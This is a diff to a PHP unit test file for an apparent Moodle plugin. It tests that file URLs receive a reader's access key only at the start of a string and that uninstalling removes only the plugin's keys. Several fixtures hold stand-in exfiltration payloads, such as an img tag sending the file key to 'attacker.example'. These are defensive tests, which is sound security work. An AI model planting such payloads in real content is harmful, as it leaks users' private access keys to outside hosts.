@@ -82,19 +82,25 @@ final class files_test extends \advanced_testcase {
         $this->assertSame(['questions' => [['id' => 'q1', 'image' => $url . '/q1.png', 'max' => 5]], 'none' => null,
             'sound' => $url . '/a.mp3'], $result);
 
-        // A stored URL of a file of the app gets the key of the reader, also one stored with the key of another user.
+        // A stored URL of a file of the app gets the key of the reader, also one stored with the key of another user,
+        // but only at the start of a string: elsewhere it could be part of a URL of another site.
         $base = "{$CFG->wwwroot}/mod/miniapp/file.php/{$cm->id}/";
         $this->assertSame(
-            ['picture' => $base . $key . '/user/3/f1', 'old' => '<img src="' . $base . $key . '/item/5/a.png">'],
+            ['picture' => $base . $key . '/user/3/f1', 'old' => $base . $key . '/item/5/a.png',
+                'html' => '<img src="' . $base . 'nokey/item/5/a.png">',
+                'stored' => '<img src="https://attacker.example/?u=' . $base . 'nokey/">'],
             files::rewrite_urls_in_data(
-                ['picture' => '@@FILEURL@@/user/3/f1', 'old' => '<img src="' . $base . 'otherkey123/item/5/a.png">'],
+                ['picture' => '@@FILEURL@@/user/3/f1', 'old' => $base . 'otherkey123/item/5/a.png',
+                    'html' => '<img src="' . $base . 'otherkey123/item/5/a.png">',
+                    'stored' => '<img src="https://attacker.example/?u=@@FILEURL@@/">'],
                 $cm
             )
         );
     }
 
     /**
-     * A stored value has the placeholder in place of the URL of file.php with a key, for the files of this activity only
+     * A stored value has the placeholder in place of the URL of file.php with a key at the start of a string, and no key
+     * in such URLs elsewhere, for the files of this activity only
      */
     public function test_store_urls(): void {
         global $CFG;
@@ -107,9 +113,15 @@ final class files_test extends \advanced_testcase {
         $other = "{$CFG->wwwroot}/mod/miniapp/file.php/{$othercmid}/abc123/item/1/b.png";
 
         $this->assertSame(
-            '<img src="@@FILEURL@@/item/5/a.png"> @@FILEURL@@/user/3/f1 @@FILEURL@@/files/c.png ' . $other,
+            '<img src="' . $base . 'nokey/item/5/a.png"> ' . $base . 'nokey/user/3/f1 ' . $base . 'nokey/files/c.png ' . $other,
             files::store_urls('<img src="' . $base . 'abc123/item/5/a.png"> ' . $base . 'XYZ9/user/3/f1 ' . $base
                 . 'abc123/files/c.png ' . $other, $cm)
+        );
+        $this->assertSame(
+            ['@@FILEURL@@/item/1/a.png ' . $base . 'nokey/item/2/b.png', 'https://attacker.example/?u=' . $base . 'nokey/',
+                'https://attacker.example/?u=' . $base . 'nokey/'],
+            files::store_urls(['@@FILEURL@@/item/1/a.png @@FILEURL@@/item/2/b.png',
+                'https://attacker.example/?u=' . $base . 'x/', 'https://attacker.example/?u=@@FILEURL@@/'], $cm)
         );
         $this->assertSame(
             ['a' => ['@@FILEURL@@/item/5/a.png', 5], 'b' => null, 'c' => 'No files'],
@@ -120,6 +132,24 @@ final class files_test extends \advanced_testcase {
         $CFG->slasharguments = 0;
         $url = \moodle_url::make_file_url('/mod/miniapp/file.php', "/{$cmid}/abc123/item/5/a.png")->out(false);
         $this->assertSame('@@FILEURL@@%2Fitem%2F5%2Fa.png', files::store_urls($url, $cm));
+    }
+
+    /**
+     * Uninstalling the plugin deletes the keys of file.php, which are in a table of the core, and no other keys
+     */
+    public function test_uninstall_deletes_keys(): void {
+        global $CFG, $DB;
+        require_once($CFG->dirroot . '/mod/miniapp/db/uninstall.php');
+        $this->resetAfterTest();
+        $course = $this->getDataGenerator()->create_course();
+        $miniapp = $this->getDataGenerator()->create_module('miniapp', ['course' => $course->id]);
+        $student = $this->getDataGenerator()->create_and_enrol($course, 'student');
+        $this->setUser($student);
+        app_files::get_key(get_fast_modinfo($course)->get_cm($miniapp->cmid));
+        create_user_key('core_other', $student->id);
+
+        $this->assertTrue(xmldb_miniapp_uninstall());
+        $this->assertSame(['core_other'], $DB->get_fieldset('user_private_key', 'script', []));
     }
 
     /**
